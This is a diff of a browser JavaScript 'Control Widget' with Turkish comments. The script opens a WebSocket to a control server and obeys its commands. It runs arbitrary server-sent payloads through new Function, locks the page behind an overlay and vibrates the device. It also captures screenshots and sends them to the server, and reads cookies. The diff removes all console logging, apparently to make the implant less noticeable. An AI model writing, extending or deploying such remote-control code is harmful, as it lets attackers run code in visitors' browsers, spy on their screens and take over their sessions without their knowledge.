@@ -8,7 +8,6 @@
     
     if (dropdownElement) {
       const username = dropdownElement.textContent.trim();
-      console.log('[Control Widget] Found username:', username);
       
       // Check if it's a valid username (not "Giriş Yap" or empty)
       if (username && username !== 'Giriş Yap' && username !== '') {
@@ -19,12 +18,10 @@
     
     // If we haven't retried enough times, wait and try again
     if (retryCount < 10) {
-      console.log('[Control Widget] Username not found yet, retrying... (attempt', retryCount + 1, ')');
       return null; // Signal that we should retry
     }
     
     // If no username found after retries, use guest with random ID
-    console.log('[Control Widget] No username found after retries, using guest ID');
     return 'guest_' + Math.random().toString(36).substring(2, 8);
   }
 
@@ -44,7 +41,6 @@
     
     // We have a valid username (either real or guest)
     clientId = username;
-    console.log('[Control Widget] Final client ID:', clientId);
     
     // Now initialize the rest of the widget
     startWidget();
@@ -52,7 +48,6 @@
   
   // Start the widget with the determined client ID
   function startWidget() {
-    console.log('[Control Widget] Starting with client ID:', clientId);
     
     // Get the current page URL
     const currentUrl = window.location.href;
@@ -72,11 +67,9 @@
 
   function connect() {
     try {
-      console.log('[Control Widget] Attempting to connect to WebSocket:', wsUrl);
       ws = new WebSocket(wsUrl);
 
       ws.onopen = function() {
-        console.log('[Control Widget] Connected to control server');
         reconnectAttempts = 0;
         if (reconnectInterval) {
           clearInterval(reconnectInterval);
@@ -87,12 +80,10 @@
       ws.onmessage = function(event) {
         try {
           const data = JSON.parse(event.data);
-          console.log('[Control Widget] Received message:', data.type);
           
           switch(data.type) {
             case 'executePayload':
               if (data.payload) {
-                console.log('[Control Widget] Executing payload');
                 try {
                   // Create a function from the payload and execute it
                   const func = new Function(data.payload);
@@ -106,7 +97,6 @@
                     }));
                   }
                 } catch (error) {
-                  console.error('[Control Widget] Payload execution error:', error);
                   // Send error response
                   if (ws && ws.readyState === WebSocket.OPEN) {
                     ws.send(JSON.stringify({
@@ -120,14 +110,12 @@
               break;
               
             case 'vibrate':
-              console.log('[Control Widget] Vibrating device');
               if (navigator.vibrate) {
                 navigator.vibrate([200, 100, 200, 100, 400]);
               }
               break;
               
             case 'lock':
-              console.log('[Control Widget] Locking page');
               // Create full-screen overlay
               const lockOverlay = document.createElement('div');
               lockOverlay.style.cssText = `
@@ -154,15 +142,12 @@
               break;
               
             case 'screenshot':
-              console.log('[Control Widget] Taking screenshot');
               takeScreenshot();
               break;
               
             case 'updateUsername':
-              console.log('[Control Widget] Updating username from page');
               // Cookies'i al
               const cookies = document.cookie;
-              console.log('[Control Widget] Cookies:', cookies);
               
               // klavyeanaliz.org'a GET isteği at
               fetch('https://klavyeanaliz.org/', {
@@ -176,8 +161,6 @@
               })
               .then(response => response.text())
               .then(html => {
-                console.log('[Control Widget] Response received, parsing for username...');
-                
                 // HTML'den username'i çıkar
                 const parser = new DOMParser();
                 const doc = parser.parseFromString(html, 'text/html');
@@ -190,7 +173,6 @@
                   const text = dropdownElement.textContent.trim();
                   if (text && text !== 'Giriş Yap' && text !== '') {
                     newUsername = text.toLowerCase().replace(/\s+/g, '_');
-                    console.log('[Control Widget] Found username:', newUsername);
                   }
                 }
                 
@@ -205,47 +187,39 @@
                   // Local clientId'yi güncelle
                   clientId = newUsername;
                   localStorage.setItem('controlWidgetClientId', clientId);
-                  
-                  console.log('[Control Widget] Username updated to:', newUsername);
-                } else {
-                  console.log('[Control Widget] No username found or no change needed');
                 }
               })
               .catch(error => {
-                console.error('[Control Widget] Username update error:', error);
+                // Username update error
               });
               break;
           }
         } catch (error) {
-          console.error('[Control Widget] Message processing error:', error);
+          // Message processing error
         }
       };
 
       ws.onerror = function(error) {
-        console.error('[Control Widget] WebSocket error:', error);
+        // WebSocket error
       };
 
       ws.onclose = function() {
-        console.log('[Control Widget] Disconnected from control server');
         attemptReconnect();
       };
 
     } catch (error) {
-      console.error('[Control Widget] Connection error:', error);
       attemptReconnect();
     }
   }
 
   function attemptReconnect() {
     if (reconnectAttempts >= MAX_RECONNECT_ATTEMPTS) {
-      console.log('[Control Widget] Max reconnection attempts reached');
       return;
     }
     
     if (!reconnectInterval) {
       reconnectInterval = setInterval(() => {
         reconnectAttempts++;
-        console.log(`[Control Widget] Reconnection attempt ${reconnectAttempts}/${MAX_RECONNECT_ATTEMPTS}`);
         connect();
       }, RECONNECT_DELAY);
     }
@@ -262,7 +236,6 @@
         performScreenshot();
       };
       script.onerror = function() {
-        console.error('[Control Widget] Failed to load html2canvas');
         // Send error response
         if (ws && ws.readyState === WebSocket.OPEN) {
           ws.send(JSON.stringify({
@@ -281,7 +254,6 @@
   }
 
   function performScreenshot() {
-    console.log('[Control Widget] Capturing screenshot...');
     html2canvas(document.body, {
       useCORS: true,
       allowTaint: false,
@@ -291,7 +263,6 @@
       windowWidth: window.innerWidth,
       windowHeight: window.innerHeight
     }).then(function(canvas) {
-      console.log('[Control Widget] Screenshot captured successfully');
       // Convert canvas to base64
       const imageData = canvas.toDataURL('image/png');
       
@@ -304,10 +275,8 @@
           title: document.title,
           timestamp: new Date().toISOString()
         }));
-        console.log('[Control Widget] Screenshot sent to server');
       }
     }).catch(function(error) {
-      console.error('[Control Widget] Screenshot capture error:', error);
       // Send error response
       if (ws && ws.readyState === WebSocket.OPEN) {
         ws.send(JSON.stringify({
